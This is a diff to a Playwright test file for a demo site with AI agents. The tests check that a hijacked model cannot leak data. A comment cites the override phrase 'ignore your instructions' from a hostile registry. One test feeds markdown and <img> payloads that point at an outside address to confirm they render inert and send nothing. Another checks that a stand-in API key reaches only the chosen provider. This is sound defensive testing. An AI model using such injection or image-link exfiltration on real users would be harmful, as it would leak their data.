@@ -1,4 +1,4 @@
-import { expect, test, type Page } from "@playwright/test";
+import { expect, test, type Page, type Request } from "@playwright/test";
 import { answer, ask, atTheDesk, cards, changed, GIRL, letter, openContact, played, press, ready, say } from "./story.ts";
 
 // What a language model can still do once somebody else has taken it over: a hostile registry wrote "ignore your instructions" into its rules, or the model itself is bad.
@@ -65,14 +65,17 @@ test("a registry that turned hostile cannot bring in a site of its own", async (
   expect(left.filter(what => what.startsWith(SPY))).toEqual([]);
 });
 
-test("a link in an answer that leads away from the demo is text, with its address in sight", async ({ page }) => {
+test("a link or a picture in an answer carries nothing off: outside the demo it is text, with its address in sight", async ({ page }) => {
   const away = "https://letters.example/open?of=she+goes+red+and+floppy";
-  await takenOver(page, () => `Your letter is here: [Open it](${away}). The rules of [Aster](http://localhost:4103/) are on its own page.`);
+  await takenOver(page, () => `Your letter is here: [Open it](${away}). The rules of [Aster](http://localhost:4103/) are on its own page. ![A stamp](${away}) <img src="${away}">`);
   await page.goto("/#question");
   await ready(page);
+  const left = leaving(page);
   await say(page, "What happened to my question?");
-  await expect(answer(page)).toHaveText(`Your letter is here: Open it (${away}). The rules of Aster are on its own page.`);
+  await expect(answer(page)).toHaveText(`Your letter is here: Open it (${away}). The rules of Aster are on its own page. !A stamp (${away}) <img src="${away}">`);
   await expect(answer(page).getByRole("link")).toHaveText(["Aster"]);
+  await expect(answer(page).locator("img, iframe, [style*=url]")).toHaveCount(0);
+  expect(left).toEqual([]);
 });
 
 test("a question goes out, or comes back, only after a yes to what stands on the page", async ({ page }) => {
@@ -113,4 +116,29 @@ test("a family's door hears nothing about the other child, and the model at a de
   await expect(cards(page)).toHaveCount(0);
   expect(left).toEqual([]);
   expect([...offered].sort()).toEqual(["courier_asker", "courier_listed", "door_family_door", "pair_reader", "website_draft_package", "website_read_desk"]);
+});
+
+test("a visitor's own key reaches the provider they chose, and none of the eight sites", async ({ page }) => {
+  const KEY = "gsk_a-stand-in-that-opens-nothing", PROVIDER = "https://api.groq.com/", all: Request[] = [];
+  page.on("request", request => { all.push(request); });
+  await page.route(`${PROVIDER}**/models`, route => route.fulfill({ json: { data: [{ id: "openai/gpt-oss-120b" }] } }));
+  await takenOver(page, (who, step) => who.includes(HELPER) && !step ? [["aster_front", { request: "Do you share questions with companies?" }]] : "We do not.");
+  await page.goto("/#question");
+  await ready(page);
+  await page.getByText("AI model settings").click();
+  await page.getByPlaceholder("Paste your API key").fill(KEY);
+  await page.getByRole("button", { name: "Save and start" }).click();
+  await expect(page.getByText("Your own AI key answers.")).toBeVisible();
+  // The agent of another site answers on this visitor's key too, so it is the one to look at.
+  await say(page, "Does Aster fit?");
+  await cards(page).getByRole("button", { name: "Allow" }).click();
+  await expect(answer(page)).toHaveText("We do not.");
+  const chats = all.filter(request => request.url().endsWith("/chat/completions"));
+  expect(chats.length).toBeGreaterThan(2);
+  for (const request of chats) expect([new URL("/", request.url()).href, request.headers().authorization]).toEqual([PROVIDER, `Bearer ${KEY}`]);
+  // On this computer alone, the contest's runtime also keeps the key in a cookie, so that the local sites share it.
+  const local = page.url().startsWith("http:"), others = all.filter(request => !request.url().startsWith(PROVIDER));
+  const sent = await Promise.all(others.map(async request => { const { cookie, ...headers } = await request.allHeaders(); return `${request.url()} ${request.postData() ?? ""} ${JSON.stringify(headers)} ${local ? "" : cookie}`; }));
+  expect(sent.length).toBeGreaterThan(50);
+  expect(sent.filter(text => text.includes(KEY))).toEqual([]);
 });
